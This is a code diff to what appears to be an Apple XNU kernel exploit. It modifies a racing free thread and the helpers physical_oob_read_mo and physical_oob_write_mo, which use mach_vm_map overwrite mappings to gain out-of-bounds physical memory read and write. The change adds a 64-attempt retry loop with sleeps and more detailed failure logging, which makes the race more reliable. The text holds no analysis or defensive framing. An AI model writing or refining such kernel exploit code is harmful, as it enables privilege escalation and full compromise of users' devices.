@@ -155,22 +155,29 @@ void *free_thread(void *arg)
 	while (goSync != 0) {
 		while (raceSync == 0);
 
-		kern_return_t kr = mach_vm_map(mach_task_self(),
-									   &freeTarget,
-									   freeTargetSize,
-									   0,
-									   VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
-									   targetObject,
-									   targetObjectOffset,
-									   0,
-									   VM_PROT_DEFAULT,
-									   VM_PROT_DEFAULT,
-									   VM_INHERIT_NONE);
+		kern_return_t kr = KERN_FAILURE;
+		int lastErr = 0;
+		for (int mapTry = 0; mapTry < 64; mapTry++) {
+			kr = mach_vm_map(mach_task_self(),
+							 &freeTarget,
+							 freeTargetSize,
+							 0,
+							 VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
+							 targetObject,
+							 targetObjectOffset,
+							 0,
+							 VM_PROT_DEFAULT,
+							 VM_PROT_DEFAULT,
+							 VM_INHERIT_NONE);
+			if (kr == KERN_SUCCESS) break;
+			lastErr = kr;
+			usleep(100);
+		}
 
 		if (kr != KERN_SUCCESS) {
-			printf("[-] mach_vm_map failed !!!\n");
-            printf("[+] freeTarget: %#llx\n", freeTarget);
-            printf("[+] targetObject: %#x\n", targetObject);
+			printf("[-] mach_vm_map failed !!! kr=%d (%s) tries=64\n", lastErr, mach_error_string(lastErr));
+			printf("[+] freeTarget: %#llx size=%#llx offset=%#llx\n", freeTarget, freeTargetSize, (uint64_t)targetObjectOffset);
+			printf("[+] targetObject: %#x\n", targetObject);
 			FAILURE(0);
 		}
 
@@ -333,7 +340,7 @@ kern_return_t physical_oob_read_mo(mach_port_t memoryObject, mach_vm_offset_t me
 									   VM_PROT_DEFAULT,
 									   VM_INHERIT_NONE);
 		if (kr != KERN_SUCCESS) {
-			printf("[+] mach_vm_map failed!!!\n");
+			printf("[+] mach_vm_map failed!!! kr=%d (%s) addr=%#llx\n", kr, mach_error_string(kr), (uint64_t)pcAddress);
 			FAILURE(0);
 		}
 		if (w == -1) {
@@ -393,7 +400,7 @@ void physical_oob_write_mo(mach_port_t memoryObject, mach_vm_offset_t memoryObje
 						 VM_INHERIT_NONE);
 						 
 		if (kr != KERN_SUCCESS) {
-			printf("[-] mach_vm_map failed!!!\n");
+			printf("[-] mach_vm_map failed!!! kr=%d (%s) addr=%#llx\n", kr, mach_error_string(kr), (uint64_t)pcAddress);
 			FAILURE(0);
 		}
 	}
